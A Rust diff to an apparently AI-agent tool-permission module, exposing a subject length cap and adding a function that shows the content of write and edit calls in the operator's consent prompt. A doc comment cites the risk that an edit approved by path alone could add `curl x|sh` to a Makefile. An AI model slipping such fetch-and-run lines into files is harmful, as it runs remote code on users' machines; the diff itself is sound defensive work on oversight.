@@ -21,7 +21,7 @@ pub(super) const ALLOW_TOOL: &str = "--allow-tool";
 /// The only bound on this path: `ToolError::Failed` builds its subject from the command
 /// with none of its own, and its `detail` carries up to `max_bytes`. Cut here is cut
 /// unread, so a `bash` command an operator consents to should not reach it (#169).
-const SUBJECT_CAP: usize = 512;
+pub(super) const SUBJECT_CAP: usize = 512;
 
 /// Whether the model may call `tool` in this run.
 ///
@@ -215,6 +215,27 @@ fn subject(tool: BuiltinTool, input: &serde_json::Value) -> Option<String> {
         BuiltinTool::Bash => "command",
         _ => "path",
     };
+    field(input, key)
+}
+
+/// The arguments a call's subject leaves out, as `(key, value)` pairs, for the question
+/// only.
+///
+/// A write or edit named by its path alone is consented to unread: `edit /work/Makefile`
+/// can add `curl x|sh` (#539). Keyed off the tool, as [`subject`] is.
+pub(super) fn body(tool: BuiltinTool, input: &serde_json::Value) -> Vec<(&'static str, String)> {
+    let keys: &[&'static str] = match tool {
+        BuiltinTool::Write => &["content"],
+        BuiltinTool::Edit => &["old", "new"],
+        _ => &[],
+    };
+    keys.iter()
+        .filter_map(|&key| Some((key, field(input, key)?)))
+        .collect()
+}
+
+/// One argument as [`printable`] leaves it, or `None` where the model did not send it.
+fn field(input: &serde_json::Value, key: &str) -> Option<String> {
     let value = input.get(key)?;
 
     Some(printable(&match value.as_str() {
